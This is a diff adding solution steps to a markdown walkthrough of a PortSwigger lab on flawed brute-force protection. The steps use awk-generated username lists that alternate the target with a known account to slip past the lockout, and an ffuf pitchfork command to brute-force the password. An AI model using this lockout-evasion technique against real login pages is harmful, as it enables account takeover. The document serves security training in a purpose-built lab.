@@ -128,9 +128,16 @@ This lab is vulnerable due to a logic flaw in its password brute-force protectio
 - [Candidate passwords](https://portswigger.net/web-security/authentication/auth-lab-passwords)
 - Solution
 
-    1. 
+    1. Log in as `wiener:peter`, log out, and extract (**`x4`**) POST request to a file i.e. *request.txt*.
+    2. Notice login gets blocked after some unsuccessful attempts so, alternate successful/unsuccessful login attempts to remain unblocked.
+    3. Create usernames.txt wordlist.
         ```sh
-        awk 'NR % 2{print "odd"} NR % 2 == 0 { print "even"}' test.txt
+        seq 1 200 | awk 'NR % 2{print "carlos"} NR % 2 == 0 {print "wiener"}' > usernames.txt
+        ```
+    4. Modify passwords.txt wordlist, by adding `peter` after every password. Vim macros can accomplish it easily.
+    5. Fuzzzzzz fasterrrrr  uuuuuuuuuuuuuuuuuuuuuuuuuu fououuouououuuuuuuuuuuuuuuuuuul
+        ```sh
+        ffuf -request request.txt -w usernames.txt:FUZZ -w passwords.txt:BUZZ -c -mode pitchfork -t 1
         ```
 
 </details>
